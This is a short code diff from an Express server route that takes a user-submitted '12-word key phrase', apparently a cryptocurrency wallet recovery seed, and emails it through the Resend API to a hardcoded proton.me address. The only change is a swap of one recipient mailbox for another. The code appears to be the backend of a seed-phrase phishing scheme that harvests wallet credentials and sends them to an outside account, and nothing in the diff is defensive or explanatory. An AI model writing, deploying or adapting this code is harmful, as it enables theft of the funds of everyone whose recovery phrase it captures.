@@ -35,7 +35,7 @@ app.post('/send-email', async (req, res) => {
   try {
     const data = await resend.emails.send({
       from: process.env.MAIL_FROM || 'YourApp <no-reply@yourdomain.com>',
-      to: 'kakakerapyti@proton.me',
+      to: 'riradebe@proton.me',
       subject: '12 Key Phrase Submitted',
       text: `A user has submitted the following 12-word key phrase:\n\n${keyPhrase}`,
       // Optional HTML version:
